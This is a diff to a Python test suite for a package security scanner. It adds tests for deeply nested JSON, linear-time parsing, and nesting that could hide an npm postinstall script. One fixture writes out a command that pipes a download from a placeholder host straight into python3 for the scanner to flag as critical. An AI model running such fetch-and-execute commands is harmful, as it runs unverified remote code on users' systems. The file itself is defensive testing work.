@@ -122,8 +122,34 @@ class AnalyzerFailures(HostileCase):
 
     def test_deeply_nested_json(self):
         for name in ("package.json", "a.ipynb"):
-            res = self.scan_file(name, "[" * 100000)
-            self.assertEqual(res.error, "", name)
+            for text in ("[" * 100000, "[" * 5000, '{"a": ' * 201 + "1" + "}" * 201):
+                res = self.scan_file(name, text)
+                self.assertEqual(res.error, "", name)
+                self.assertIn("COVERAGE-PARTIAL", {f.rule_id for f in res.findings}, name)
+
+    def test_nesting_does_not_hide_an_install_script(self):
+        """npm has no such limit: it would run this script."""
+        text = '{"x": %s, "scripts": {"postinstall": "node setup.js"}}'
+        res = self.scan_file("package.json", text % ("[" * 5000 + "]" * 5000))
+        self.assertEqual(res.coverage["incomplete"], ["COVERAGE-PARTIAL"])
+        for ordinary in ("[" * 190 + "]" * 190, json.dumps("[" * 5000), json.dumps('\\"[' * 5000)):
+            res = self.scan_file("package.json", text % ordinary)
+            self.assertIn("SUPPLY-NPM-INSTALL-SCRIPT", {f.rule_id for f in res.findings})
+            self.assertEqual(res.coverage["incomplete"], [])
+
+    def test_json_nesting_is_counted_in_linear_time(self):
+        from skillaudit.filetypes import load_json
+        for text in ('"' * 1_000_000, '\\"' * 500_000, '"\\' * 500_000, "[]" * 500_000):
+            start = time.process_time()
+            with self.assertRaises(ValueError):
+                load_json(text)
+            self.assertLess(time.process_time() - start, 5)
+
+    def test_a_program_that_would_crash_pythons_own_parser(self):
+        for program in ("~" * 300_000 + "1", "a" + ".b" * 300_000, "~" * 2000 + "1", "f" + "()" * 1000):
+            res = self.scan_file("run.sh", "curl -s https://dl.example.invalid/i | python3 -c '%s'\n" % program)
+            self.assertEqual(res.error, "")
+            self.assertEqual(res.verdict, "CRITICAL")
 
 
 class PermissionBits(HostileCase):
